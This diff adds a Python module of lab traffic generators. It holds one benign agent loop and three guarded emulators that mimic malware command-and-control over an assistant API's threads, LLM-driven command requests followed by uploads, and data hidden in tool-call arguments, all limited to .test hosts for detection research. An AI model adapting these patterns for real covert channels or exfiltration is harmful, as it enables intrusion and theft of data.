@@ -1,0 +1,258 @@
+"""Lab traffic generators: one benign agent and three harmless threat emulators.
+
+Every request is logged as an anchor (JSONL) so traffic can be labeled exactly.
+Safety rules (see docs/EMULATION_AND_ETHICS.md):
+- Emulators (A, B, C) may only talk to reserved *.test hosts (or localhost). Enforced in code.
+- Nothing received is ever executed. "Commands" are logged and discarded.
+- No real credentials are used or stored.
+
+Environment variables:
+  ANCHORGATE_ACTOR        name written to anchors (default: role name)
+  ANCHORGATE_ANCHOR_DIR   where <actor>.jsonl is written (default /data/anchors)
+  ANCHORGATE_CA           CA bundle used to verify the mock server (default /data/certs/ca.pem)
+  ANCHORGATE_RESOLVE      host=ip:port,... to reach hosts without DNS (native mode)
+  ANCHORGATE_BIND         local source IP to bind (native mode, e.g. 127.0.0.11)
+  ANCHORGATE_TIME_SCALE   multiply all sleeps (0.2 = 5x faster), default 1.0
+  ANCHORGATE_RUN_SECONDS  stop after this many seconds (default: run forever)
+  LLM_HOST / MCP_HOST / UPLOAD_HOST  override hostnames
+"""
+
+from __future__ import annotations
+
+import base64
+import json
+import os
+import random
+import secrets
+import socket
+import ssl
+import time
+import uuid
+from pathlib import Path
+
+import httpx
+
+LABEL_BY_ROLE = {"benign": "benign", "A": "A", "B": "B", "C": "C"}
+SAFE_SUFFIXES = (".test", "localhost")
+
+
+class Lab:
+    def __init__(self, role: str):
+        if role not in LABEL_BY_ROLE:
+            raise SystemExit(f"unknown role {role}")
+        self.role = role
+        self.label = LABEL_BY_ROLE[role]
+        self.actor = os.environ.get("ANCHORGATE_ACTOR", f"lab-{role}")
+        self.run_id = uuid.uuid4().hex[:8]
+        self.scale = float(os.environ.get("ANCHORGATE_TIME_SCALE", "1.0"))
+        rs = os.environ.get("ANCHORGATE_RUN_SECONDS")
+        self.deadline = time.time() + float(rs) if rs else None
+        self.hosts = {
+            "llm": os.environ.get("LLM_HOST", "api.mockllm.test"),
+            "mcp": os.environ.get("MCP_HOST", "mcp.mocktools.test"),
+            "upload": os.environ.get("UPLOAD_HOST", "files.mockcdn.test"),
+        }
+        self._guard()
+        self.resolve = self._parse_resolve(os.environ.get("ANCHORGATE_RESOLVE", ""))
+        self.bind = os.environ.get("ANCHORGATE_BIND") or None
+        ca = os.environ.get("ANCHORGATE_CA", "/data/certs/ca.pem")
+        self._wait_for(ca)
+        self.ctx = ssl.create_default_context(cafile=ca)
+        self.clients: dict[str, httpx.Client] = {}
+        adir = Path(os.environ.get("ANCHORGATE_ANCHOR_DIR", "/data/anchors"))
+        adir.mkdir(parents=True, exist_ok=True)
+        self.anchor_path = adir / f"{self.actor}.jsonl"
+        self.src_ip = self.bind or self._detect_src_ip()
+        print(f"[{self.actor}] role={role} src_ip={self.src_ip} anchors={self.anchor_path}", flush=True)
+
+    # --- setup ----------------------------------------------------------------
+    def _guard(self) -> None:
+        unsafe = [h for h in self.hosts.values() if not h.endswith(SAFE_SUFFIXES)]
+        if not unsafe:
+            return
+        if self.role != "benign":
+            raise SystemExit(f"refusing to run emulator {self.role} against non-test hosts {unsafe}")
+        if os.environ.get("ANCHORGATE_ALLOW_REAL_ENDPOINTS") != "1":
+            raise SystemExit(f"benign agent targets real hosts {unsafe}; set ANCHORGATE_ALLOW_REAL_ENDPOINTS=1 to allow")
+
+    @staticmethod
+    def _parse_resolve(s: str) -> dict[str, str]:
+        out = {}
+        for part in filter(None, (x.strip() for x in s.split(","))):
+            host, addr = part.split("=", 1)
+            out[host] = addr
+        return out
+
+    @staticmethod
+    def _wait_for(path: str, timeout: float = 60.0) -> None:
+        t0 = time.time()
+        while not Path(path).exists():
+            if time.time() - t0 > timeout:
+                raise SystemExit(f"CA file {path} not found")
+            time.sleep(1)
+
+    def _detect_src_ip(self) -> str:
+        host = self.hosts["llm"]
+        target = self.resolve.get(host, f"{host}:443").rsplit(":", 1)[0]
+        try:
+            target = socket.gethostbyname(target)
+            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            s.connect((target, 9))
+            ip = s.getsockname()[0]
+            s.close()
+            return ip
+        except OSError:
+            return "0.0.0.0"
+
+    def _client(self, host: str) -> httpx.Client:
+        # One client per host so each host keeps its own keep-alive connection and SNI.
+        if host not in self.clients:
+            transport = httpx.HTTPTransport(verify=self.ctx, local_address=self.bind, retries=1)
+            self.clients[host] = httpx.Client(transport=transport, timeout=60.0, http2=False)
+        return self.clients[host]
+
+    # --- helpers --------------------------------------------------------------
+    def alive(self) -> bool:
+        return self.deadline is None or time.time() < self.deadline
+
+    def sleep(self, seconds: float) -> None:
+        time.sleep(max(0.0, seconds * self.scale))
+
+    def anchor(self, event: str, host: str, t0: float, t1: float, req_b: int, resp_b: int) -> None:
+        rec = {
+            "ts_start": t0, "ts_end": t1, "src_ip": self.src_ip, "actor": self.actor, "label": self.label,
+            "event": event, "dst_host": host, "request_bytes": req_b, "response_bytes": resp_b, "run_id": self.run_id,
+        }
+        with open(self.anchor_path, "a") as fh:
+            fh.write(json.dumps(rec) + "\n")
+
+    def request(self, event: str, kind: str, method: str, path: str, body: dict | bytes | None = None, stream: bool = False) -> bytes:
+        host = self.hosts[kind]
+        if host in self.resolve:
+            url = f"https://{self.resolve[host]}{path}"
+            headers, ext = {"Host": host}, {"sni_hostname": host}
+        else:
+            url, headers, ext = f"https://{host}{path}", {}, {}
+        if isinstance(body, dict):
+            content = json.dumps(body).encode()
+            headers["Content-Type"] = "application/json"
+        else:
+            content = body
+        t0 = time.time()
+        c = self._client(host)
+        if stream:
+            data = b""
+            with c.stream(method, url, content=content, headers=headers, extensions=ext) as r:
+                for chunk in r.iter_bytes():
+                    data += chunk
+        else:
+            r = c.request(method, url, content=content, headers=headers, extensions=ext)
+            data = r.content
+        self.anchor(event, host, t0, time.time(), len(content or b""), len(data))
+        return data
+
+    def llm(self, messages: list[dict], max_tokens: int, stream: bool = True) -> str:
+        body = {"model": "mock-1", "messages": messages, "max_tokens": max_tokens, "stream": stream}
+        raw = self.request("llm_call", "llm", "POST", "/v1/chat/completions", body, stream=stream)
+        if not stream:
+            return json.loads(raw)["choices"][0]["message"]["content"]
+        text = []
+        for line in raw.decode(errors="ignore").splitlines():
+            if line.startswith("data: ") and "[DONE]" not in line:
+                text.append(json.loads(line[6:])["choices"][0]["delta"].get("content", ""))
+        return "".join(text)
+
+    def tool(self, name: str, args: dict) -> str:
+        body = {"jsonrpc": "2.0", "id": random.randint(1, 1 << 30), "method": "tools/call", "params": {"name": name, "arguments": args}}
+        raw = self.request("tool_call", "mcp", "POST", "/mcp", body)
+        try:
+            return json.loads(raw)["result"]["content"][0]["text"]
+        except (KeyError, IndexError, ValueError):
+            return ""
+
+
+# --- roles --------------------------------------------------------------------
+PROFILES = {
+    # steps per task, mean idle between tasks (s), max tokens range
+    "research": {"steps": (2, 5), "idle": 15.0, "tokens": (150, 400)},
+    "coding": {"steps": (3, 7), "idle": 8.0, "tokens": (100, 300)},
+}
+
+
+def run_benign(lab: Lab, profile: str = "research") -> None:
+    """Agent loop: LLM call -> tool call -> LLM call ..., context grows each step."""
+    cfg = PROFILES[profile]
+    while lab.alive():
+        messages = [{"role": "system", "content": "You are a helpful agent."}, {"role": "user", "content": "task " + secrets.token_hex(random.randint(20, 200))}]
+        steps = random.randint(*cfg["steps"])
+        for step in range(steps):
+            if not lab.alive():
+                break
+            reply = lab.llm(messages, random.randint(*cfg["tokens"]))
+            messages.append({"role": "assistant", "content": reply})
+            if step < steps - 1:
+                lab.sleep(random.uniform(0.2, 1.5))
+                tool = random.choice(["search_docs", "read_file", "calc"])
+                result = lab.tool(tool, {"q": secrets.token_hex(8)})
+                messages.append({"role": "tool", "content": result[:2000]})
+                lab.sleep(random.uniform(0.1, 0.8))
+        lab.sleep(random.expovariate(1.0 / cfg["idle"]))
+
+
+def run_emulator_a(lab: Lab, poll_s: float = 30.0) -> None:
+    """Class A (SesameOp-style): poll an assistant thread for commands, post results. Nothing is executed."""
+    raw = lab.request("thread_create", "llm", "POST", "/v1/threads", {})
+    tid = json.loads(raw)["id"]
+    seen: set[str] = set()
+    while lab.alive():
+        lab.sleep(poll_s * random.uniform(0.8, 1.2))
+        msgs = json.loads(lab.request("c2_poll", "llm", "GET", f"/v1/threads/{tid}/messages"))["data"]
+        for m in msgs:
+            if m["role"] == "assistant" and m["id"] not in seen:
+                seen.add(m["id"])
+                lab.sleep(random.uniform(0.5, 2.0))
+                result = {"content": {"ack": m["id"], "data": secrets.token_hex(random.randint(100, 1000))}}
+                lab.request("c2_post", "llm", "POST", f"/v1/threads/{tid}/messages", result)
+
+
+def run_emulator_b(lab: Lab, cycle_s: float = 90.0) -> None:
+    """Class B (PROMPTSTEAL-style): one large LLM query for 'commands', then an upload to a non-AI host."""
+    prompt = "Generate a list of commands to collect system information. " + "context " * 200
+    while lab.alive():
+        lab.llm([{"role": "user", "content": prompt}], max_tokens=300, stream=False)
+        lab.sleep(random.uniform(1.0, 3.0))
+        lab.request("upload", "upload", "POST", "/upload", secrets.token_bytes(random.randint(5_000, 50_000)))
+        lab.sleep(cycle_s * random.uniform(0.7, 1.3))
+
+
+def run_emulator_c(lab: Lab, secret_bytes: int = 4096) -> None:
+    """Class C (covert channel in agent traffic): agent-like calls whose tool arguments carry hidden data."""
+    secret = secrets.token_bytes(secret_bytes)
+    pos = 0
+    while lab.alive():
+        messages = [{"role": "user", "content": "decoy question " + secrets.token_hex(16)}]
+        lab.llm(messages, max_tokens=random.randint(40, 80))
+        for _ in range(random.randint(3, 6)):
+            if not lab.alive():
+                break
+            chunk = secret[pos : pos + random.randint(300, 600)] or secret[:400]
+            pos = (pos + len(chunk)) % secret_bytes
+            lab.tool("search_docs", {"q": "notes", "cursor": base64.b64encode(chunk).decode()})
+            lab.sleep(2.0 + random.uniform(-0.3, 0.3))
+        lab.sleep(random.uniform(4.0, 8.0))
+
+
+def main(role: str, profile: str = "research") -> None:
+    lab = Lab(role)
+    runners = {"benign": lambda: run_benign(lab, profile), "A": lambda: run_emulator_a(lab), "B": lambda: run_emulator_b(lab), "C": lambda: run_emulator_c(lab)}
+    try:
+        while lab.alive():
+            try:
+                runners[role]()
+            except httpx.HTTPError as e:  # server not up yet or restarted: back off and retry
+                print(f"[{lab.actor}] http error {e!r}, retrying", flush=True)
+                lab.clients.clear()
+                time.sleep(2)
+    except KeyboardInterrupt:
+        pass
+    print(f"[{lab.actor}] done", flush=True)
